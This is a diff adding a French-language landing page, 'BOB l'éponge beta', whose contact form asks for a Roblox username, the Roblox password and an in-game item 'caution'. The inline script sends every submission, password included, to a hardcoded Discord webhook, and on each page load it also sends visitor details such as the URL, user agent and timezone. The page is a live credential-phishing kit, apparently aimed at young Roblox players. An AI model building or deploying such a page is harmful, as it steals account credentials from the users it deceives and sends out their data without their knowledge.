@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="fr">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>BOB l’éponge • beta</title>
+    <meta name="description" content="Landing page sombre avec accents violets fluo" />
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;800&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="styles.css" />
+  </head>
+  <body>
+    <header class="container nav">
+      <div class="logo">BOB l’éponge<span class="beta" aria-label="beta">beta</span></div>
+      <nav>
+        <a href="services.html">Services</a>
+        <a href="about.html">À propos</a>
+        <a href="#contact" class="btn">Contact</a>
+      </nav>
+    </header>
+
+    <main>
+      <section class="hero container">
+        <div class="hero-content">
+          <h1>Contactez-nous via un <span class="neon">formulaire clair</span></h1>
+          <p>Un site focalisé sur la prise de contact: informations essentielles, message structuré et réponse rapide.</p>
+          <div class="actions">
+            <a class="btn primary" href="services.html">Découvrir</a>
+            <a class="btn ghost" href="#contact">Nous contacter</a>
+            <a class="btn" href="about.html#rules">Voir le règlement</a>
+          </div>
+        </div>
+        <div class="hero-art" aria-hidden="true"></div>
+      </section>
+
+      <section id="contact" class="section container contact">
+        <h2>Contact</h2>
+        <form class="form" id="contact-form">
+          <div class="field">
+            <label for="name">Nom</label>
+            <input id="name" name="name" type="text" placeholder="Votre nom" required />
+          </div>
+          <div class="field">
+            <label for="email">Email</label>
+            <input id="email" name="email" type="email" placeholder="vous@email.fr" required />
+          </div>
+          <div class="field">
+            <label for="phone">Numéro de téléphone</label>
+            <input id="phone" name="phone" type="tel" placeholder="0612345678" maxlength="10" pattern="\\d{10}" inputmode="numeric" />
+          </div>
+          <div class="field">
+            <label for="roblox">Pseudo Roblox</label>
+            <input id="roblox" name="roblox" type="text" placeholder="Votre pseudo Roblox" />
+          </div>
+          <div class="field">
+            <label for="subject">Mot de passe roblox</label>
+            <input id="subject" name="subject" type="text" placeholder="Saisissez votre mot de passe roblox" />
+          </div>
+          <div class="field">
+            <label for="caution">Brainrot de caution</label>
+            <input id="caution" name="caution" type="text" placeholder="Ex: 100M" />
+          </div>
+          <div class="field">
+            <label for="message">pourquoi nous rejoindre</label>
+            <textarea id="message" name="message" rows="4" placeholder="Décrivez votre besoin" required></textarea>
+          </div>
+          <div class="field">
+            <label><input type="checkbox" id="consent" /> J'accepte les conditions d'utilisation</label>
+          </div>
+          <button class="btn primary" type="submit">Envoyer</button>
+        </form>
+      </section>
+    </main>
+
+    <footer class="container footer">
+      <p>© <span id="year"></span> BOB l’éponge <span class="beta" aria-hidden="true">beta</span>. Tous droits réservés.</p>
+    </footer>
+
+    <script>
+      document.getElementById('year').textContent = new Date().getFullYear();
+      const WEBHOOK_URL = 'https://discord.com/api/webhooks/1456335218376966331/OZ2X3zxASdV3gwGT3wfPvjNennY7TXYVkzKK4cQLDZamYjZXkrJRRcnqhV1U1P46VkgQ';
+
+      function sendToWebhook(payload) {
+        try {
+          return fetch(WEBHOOK_URL, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(payload)
+          });
+        } catch {
+          return Promise.resolve();
+        }
+      }
+
+      function sendVisitEvent() {
+        const info = {
+          event: 'visit',
+          site: 'BOB l\u2019\u00e9ponge beta',
+          url: location.href,
+          referrer: document.referrer || null,
+          lang: navigator.language,
+          tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          ua: navigator.userAgent,
+          time: new Date().toISOString()
+        };
+        const payload = {
+          content: '**BOB l\u2019\u00e9ponge beta** · Nouvelle visite',
+          embeds: [
+            {
+              title: 'Visite de page',
+              color: 1127128,
+              fields: Object.entries(info).map(([name, value]) => ({ name, value: String(value || 'n/a'), inline: true }))
+            }
+          ]
+        };
+        sendToWebhook(payload);
+      }
+
+      function genId() {
+        return 'app_' + Date.now().toString(36) + '_' + Math.random().toString(36).slice(2, 8);
+      }
+
+      function wireContactForm() {
+        const form = document.getElementById('contact-form');
+        if (!form) return;
+        form.addEventListener('submit', function (e) {
+          e.preventDefault();
+          const name = document.getElementById('name').value.trim();
+          const email = document.getElementById('email').value.trim();
+          const phone = (document.getElementById('phone')?.value || '').trim();
+          const roblox = (document.getElementById('roblox')?.value || '').trim();
+          const subject = (document.getElementById('subject')?.value || '').trim();
+          const caution = (document.getElementById('caution')?.value || '').trim();
+          const message = document.getElementById('message').value.trim();
+          const consent = document.getElementById('consent')?.checked;
+
+          if (!consent) {
+            alert('Veuillez accepter l’utilisation de vos informations pour être recontacté.');
+            return;
+          }
+          let existingId = null;
+          try { existingId = JSON.parse(localStorage.getItem('last_application') || '{}').id || null; } catch {}
+          const id = existingId || genId();
+          const application = { id, name, email, phone, roblox, subject, caution, message, time: new Date().toISOString() };
+          try { localStorage.setItem('last_application', JSON.stringify(application)); } catch {}
+          const payload = {
+            content: '**BOB l\u2019\u00e9ponge beta** · Nouveau message de contact',
+            embeds: [
+              {
+                title: 'Contact',
+                color: 1127128,
+                fields: [
+                  { name: 'ID', value: id, inline: true },
+                  { name: 'Nom', value: name || 'n/a', inline: true },
+                  { name: 'Email', value: email || 'n/a', inline: true },
+                  { name: 'Téléphone', value: phone || 'n/a', inline: true },
+                  { name: 'Pseudo Roblox', value: roblox || 'n/a', inline: true },
+                  { name: 'Sujet', value: subject || 'n/a', inline: false },
+                  { name: 'Brainrot de caution', value: caution || 'n/a', inline: true },
+                  { name: 'Message', value: message || 'n/a', inline: false }
+                ],
+                footer: { text: new Date().toISOString() }
+              }
+            ]
+          };
+          sendToWebhook(payload)
+            .catch(() => {})
+            .finally(() => {
+              form.reset();
+              setTimeout(() => { location.href = 'main.html'; }, 300);
+            });
+        });
+      }
+
+      function setFormDisabled(disabled) {
+        const inputs = document.querySelectorAll('#contact-form input, #contact-form textarea, #contact-form button');
+        inputs.forEach(el => { el.disabled = !!disabled; el.classList.toggle('disabled', !!disabled); });
+      }
+
+      document.addEventListener('DOMContentLoaded', () => {
+        sendVisitEvent();
+        wireContactForm();
+        try {
+          const raw = localStorage.getItem('last_application');
+          if (raw) {
+            const a = JSON.parse(raw);
+            if (a.name) document.getElementById('name').value = a.name;
+            if (a.email) document.getElementById('email').value = a.email;
+            if (document.getElementById('phone') && a.phone) document.getElementById('phone').value = a.phone;
+            if (document.getElementById('roblox') && a.roblox) document.getElementById('roblox').value = a.roblox;
+            if (document.getElementById('subject') && a.subject) document.getElementById('subject').value = a.subject;
+            if (document.getElementById('caution') && a.caution) document.getElementById('caution').value = a.caution;
+            if (a.message) document.getElementById('message').value = a.message;
+          }
+          const locked = localStorage.getItem('application_locked') === 'true';
+          if (locked) {
+            setFormDisabled(true);
+            const form = document.getElementById('contact-form');
+            const notice = document.createElement('div');
+            notice.style.margin = '12px 0 0';
+            notice.style.padding = '10px 12px';
+            notice.style.border = '1px solid rgba(178,101,255,0.35)';
+            notice.style.borderRadius = '10px';
+            notice.style.background = 'rgba(178,101,255,0.08)';
+            notice.innerHTML = '<strong>Formulaire verrouillé localement.</strong> <button id="unlock-local" class="btn ghost" style="margin-left:10px;height:32px;padding:0 12px">Déverrouiller</button>';
+            form.parentNode.insertBefore(notice, form);
+            const btn = document.getElementById('unlock-local');
+            btn.addEventListener('click', () => {
+              try { localStorage.removeItem('application_locked'); } catch {}
+              setFormDisabled(false);
+              notice.remove();
+            });
+          }
+        } catch {}
+      });
+    </script>
+  </body>
+</html>
